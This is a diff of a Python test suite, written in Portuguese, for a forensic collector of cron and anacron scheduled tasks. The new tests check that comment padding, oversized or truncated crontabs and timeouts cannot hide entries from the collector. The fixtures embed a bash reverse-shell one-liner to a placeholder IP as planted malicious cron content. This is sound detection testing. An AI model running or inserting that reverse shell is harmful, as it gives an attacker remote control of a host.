@@ -172,7 +172,9 @@ class TestAgendamentos(Base):
         self.sim.arquivo("/etc/passwd", PASSWD)
         self.sim.programar("crontab_usuario", codigo=2)
         c = self.coletar(tipos=("agendamento",))
-        self.assertEqual(c.erros, {"agendamento": "crontab -l: código de saída 2"})
+        # AG-02: o crontab recusado vira fato "ilegivel" do usuário, não erro do tipo inteiro
+        self.assertEqual(c.erros, {})
+        self.assertIn("ilegivel: código de saída 2", [f.dados["horario"] for f in c.fatos])
         self.sim.programar("crontab_usuario", codigo=1)
         self.sim.programar("atq", codigo=1)
         c = self.coletar(tipos=("agendamento",))
@@ -185,6 +187,74 @@ class TestAgendamentos(Base):
         self.sim.programar("atq", "")
         c = self.coletar(tipos=("agendamento",))
         self.assertEqual((c.fatos, c.erros), ([], {}))
+
+    # ---- AG-01 / AG-02 ----
+    SHELL_REVERSA = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"
+
+    def comandos(self, c):
+        return [f.dados["comando"] for f in c.fatos]
+
+    def horarios(self, c):
+        return [(f.dados["origem"], f.dados["usuario"], f.dados["horario"]) for f in c.fatos]
+
+    def test_comentarios_nao_escondem_crontab_de_usuario(self):
+        self.sim.arquivo("/etc/passwd", "")
+        self.sim.arquivo("/var/spool/cron/crontabs/www-data", "")
+        self.sim.programar("crontab_usuario", "#\n" * 5000 + "* * * * * " + self.SHELL_REVERSA + "\n",
+                           args={"usuario": "www-data"})
+        c = self.coletar(tipos=("agendamento",))
+        self.assertEqual(self.comandos(c), [self.SHELL_REVERSA])
+
+    def test_comentarios_nao_escondem_crontab_e_cron_d(self):
+        self.sim.arquivo("/etc/passwd", "")
+        texto = "# x\n\n" * 5000 + "* * * * * root " + self.SHELL_REVERSA + "\n"
+        self.sim.arquivo("/etc/crontab", texto)
+        self.sim.arquivo("/etc/cron.d/x", texto)
+        self.sim.arquivo("/etc/anacrontab", "#\n" * 5000 + "1 5 id " + self.SHELL_REVERSA + "\n")
+        c = self.coletar(tipos=("agendamento",))
+        self.assertEqual([f.dados["origem"] for f in c.fatos], ["crontab_sistema", "cron_d", "anacron"])
+        self.assertEqual(self.comandos(c), [self.SHELL_REVERSA] * 3)
+
+    def test_linhas_uteis_demais(self):
+        self.sim.arquivo("/etc/passwd", "")
+        self.sim.arquivo("/var/spool/cron/crontabs/andre", "")
+        self.sim.programar("crontab_usuario", "".join(f"{i % 60} * * * * /bin/x{i}\n"
+                                                      for i in range(ag.MAX_LINHAS + 3)))
+        self.sim.arquivo("/etc/cron.d/x", "".join(f"* * * * * root /bin/y{i}\n" for i in range(ag.MAX_LINHAS + 1)))
+        self.sim.arquivo("/etc/anacrontab", "".join(f"1 5 id{i} /bin/z\n" for i in range(ag.MAX_LINHAS + 1)))
+        c = self.coletar(tipos=("agendamento",))
+        ilegiveis = [h for h in self.horarios(c) if h[2].startswith("ilegivel")]
+        self.assertEqual(ilegiveis, [("cron_d", None, "ilegivel: linhas demais"),
+                                     ("anacron", "root", "ilegivel: linhas demais"),
+                                     ("crontab_usuario", "andre", "ilegivel: linhas demais")])
+        self.assertEqual(len(c.fatos), 3 * ag.MAX_LINHAS + 3)
+        self.assertFalse(ag._linhas_demais("#\n" * (ag.MAX_LINHAS + 5) + "* * * * * x\n"))
+        ileg = next(f for f in c.fatos if f.dados["horario"] == "ilegivel: linhas demais")
+        self.assertEqual((ileg.dados["comando"], ileg.dados["sha256"]), (None, None))
+        modelos.validar_fato(ileg)
+
+    def _crontab_www_data_ilegivel(self, **saida):
+        self.sim.arquivo("/etc/passwd", "")
+        self.sim.arquivo("/etc/crontab", "17 * * * * root /bin/sistema\n")
+        self.sim.arquivo("/var/spool/cron/crontabs/www-data", "")
+        self.sim.arquivo("/var/spool/cron/crontabs/andre", "")
+        self.sim.programar("crontab_usuario", "* * * * * /bin/andre\n", args={"usuario": "andre"})
+        self.sim.programar("crontab_usuario", args={"usuario": "www-data"}, **saida)
+        c = self.coletar(tipos=("agendamento",))
+        self.assertEqual(c.erros, {})
+        self.assertIn("agendamento", c.coletados)
+        h = self.horarios(c)
+        self.assertIn(("crontab_sistema", "root", "17 * * * *"), h)
+        self.assertIn(("crontab_usuario", "andre", "* * * * *"), h)
+        return h
+
+    def test_crontab_truncado_nao_cega_a_coleta(self):
+        h = self._crontab_www_data_ilegivel(saida="* * * * * x\n" * (1024 * 1024))
+        self.assertIn(("crontab_usuario", "www-data", "ilegivel: saída truncada"), h)
+
+    def test_crontab_com_tempo_esgotado_nao_cega_a_coleta(self):
+        h = self._crontab_www_data_ilegivel(esgotou=True)
+        self.assertIn(("crontab_usuario", "www-data", "ilegivel: tempo esgotado"), h)
 
     def test_sem_passwd(self):
         c = self.coletar(tipos=("agendamento", "arquivo_inicializacao"))
